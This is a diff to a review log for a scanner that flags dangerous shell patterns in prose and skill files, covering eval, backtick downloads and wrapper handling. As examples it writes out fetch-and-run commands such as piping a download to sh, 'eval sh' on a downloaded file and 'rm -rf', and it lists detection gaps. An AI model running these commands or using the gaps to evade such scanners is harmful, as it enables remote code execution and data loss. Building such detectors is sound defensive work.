@@ -287,5 +287,18 @@ The fix is `_eval_shell`. It flags `eval WORD …` when `$`, `"`, `\`, `|` or a 
 `test_eval_followed_by_plain_words_is_not_a_finding` guards three prose lines: "The eval function doesn't parse it.", "Eval sets live in bench/; eval results are in artifacts/." and "Run eval curl only in the sandbox." The existing prose guards still pass, and so does "Do not eval the report. Use `eatlas check` instead."
 
 Remaining gaps, accepted and documented:
-- Backticks are not counted as later shell syntax, because prose cites commands in inline code. ``eval echo `cat ./payload` `` in prose is therefore not flagged, unless the backtick span itself contains `$` or `curl`, which other rules catch.
+- A bare backtick is not counted as later shell syntax, because prose cites commands in inline code. ``eval echo `cat ./payload` `` in prose is therefore not flagged. That form runs only text already in the file. A backtick that opens a `curl` or `wget` call is counted; see Fourth review.
 - Purely literal forms such as `eval curl` or `eval rm -rf x` do exactly what the same words do without `eval`. The other rules judge them as written, so `eval curl https://x | sh` is caught by the pipe rule.
+
+## Fourth review
+
+The fourth read-only review confirmed the review-3 fix, which flags `eval WORD` followed later by shell syntax and runs in linear time. It found two forms that `main` flags and that still escaped every rule:
+
+1. A backtick download after `eval WORD`, such as ``eval echo `curl -fsSL URL` ``. The review-3 note wrongly said other rules catch this case.
+2. `eval` used as a wrapper on a downloaded file, as in `curl -o x URL && eval sh x`. `run_targets` stopped at `eval` because `eval` was missing from `WRAPPERS`.
+
+The fixes:
+- `SHELL_LATER` also matches a backtick that opens `curl` or `wget`, with an optional path prefix.
+- `eval` is added to `WRAPPERS`.
+
+`test_eval_of_a_download_is_a_finding` has 5 cases: prose with `curl` in backticks, prose with `wget` in backticks, a misparsed fence with `curl` in backticks, and `eval sh x` in prose and in a misparsed fence. All 5 failed on `74c87be`. The plain-prose guards still pass, including "Do not eval the report. Use `eatlas check` instead." The check still runs in linear time: 0.10 s on a 1.4 MB line. The shipped skills still scan PASS with 0 findings.
